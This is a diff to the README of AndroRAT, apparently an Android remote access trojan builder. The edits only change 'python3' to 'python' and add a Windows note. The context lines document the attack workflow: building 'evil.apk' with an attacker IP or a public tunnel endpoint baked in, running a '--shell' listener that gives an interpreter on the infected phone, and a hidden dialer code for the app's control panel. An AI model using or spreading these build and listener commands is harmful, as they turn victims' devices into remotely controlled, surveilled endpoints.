@@ -80,9 +80,9 @@ out a plain `host:port` endpoint. Two free options qualify:
 
 ```bash
 # bore, with a pinned public port so the APK keeps working across restarts
-python3 androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
+python androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
 # Pinggy over ssh (zero install; tunnel dies after 60 min on the free tier)
-python3 androRAT.py --build --tunnel pinggy -o evil.apk
+python androRAT.py --build --tunnel pinggy -o evil.apk
 ```
 
 ### Why not zrok or Cloudflare free tier?
@@ -103,6 +103,11 @@ from the tunnel). That migration is the top roadmap item.
 
 ## Usage (Windows and Linux)
 
+> **Windows note:** the examples below say `python` — that is the command that
+> works in PowerShell/cmd. `python3` on Windows is the Microsoft Store stub and
+> prints "Python was not found". On some Linux/macOS systems the command is
+> `python3` instead.
+
 * To get the control panel of the app dial `*#*#1337#*#*` (For now it has only two options `Restart Activity` and `Uninstall`)
 > Note: In order to use this feature in some devices you need to enable the option `display pop-up windows running in background` from the settings.
 
@@ -120,7 +125,7 @@ the TODO below for regenerating it wholesale).
 
 ```
 Usage:
-  python3 androRAT.py --build --tunnel [bore|pinggy] [flags]
+  python androRAT.py --build --tunnel [bore|pinggy] [flags]
   Flags:
     -p, --port              LOCAL port to forward (optional, default 8000)
     -o, --output            Name for the apk file (optional, default "karma.apk")
@@ -130,7 +135,7 @@ Usage:
 
 ```
 Usage:
-  python3 androRAT.py --build [flags]
+  python androRAT.py --build [flags]
   Flags:
     -i, --ip                Attacker IP or hostname (required)
     -p, --port              Attacker port number (required, 1-65535)
@@ -159,7 +164,7 @@ Or you can manually build the apk by importing [Android Code](Android_Code) fold
 ### `shell` mode
 ```
 Usage:
-  python3 androRAT.py --shell [flags]
+  python androRAT.py --shell [flags]
   Flags:
     -i, --ip                Listener IP address (0.0.0.0 to accept from anywhere)
     -p, --port              Listener port number
@@ -238,7 +243,7 @@ friend's WiFi, or anywhere else.
    port, **bakes the endpoint into the APK**, and starts the listener + web
    console on your machine:
    ```bash
-   python3 androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
+   python androRAT.py --build --tunnel bore --tunnel-port 41235 -o evil.apk
    ```
    Output ends with something like:
    ```
@@ -270,17 +275,17 @@ test.
 ## Examples
 
 * To build the apk using a public tunnel which will also set the listener:
-```python3 androRAT.py --build --tunnel bore -o evil.apk```
+```python androRAT.py --build --tunnel bore -o evil.apk```
 
 * To build the apk using desired ip and port:
-```python3 androRAT.py --build -i 192.168.x.x -p 8000 -o evil.apk```
+```python androRAT.py --build -i 192.168.x.x -p 8000 -o evil.apk```
 
 * To get the interpreter:
-```python3 androRAT.py --shell -i 0.0.0.0 -p 8000```
+```python androRAT.py --shell -i 0.0.0.0 -p 8000```
 
 ## Tests and CI
 
-* `python3 -m pytest tests/` — 37 tests covering the protocol session layer, the web console and the logger
+* `python -m pytest tests/` — 37 tests covering the protocol session layer, the web console and the logger
   (framing, split/merged messages, disconnects), the smali config patcher,
   input validation, and file-transfer parsing.
 * GitHub Actions runs the Python tests and builds the Android app
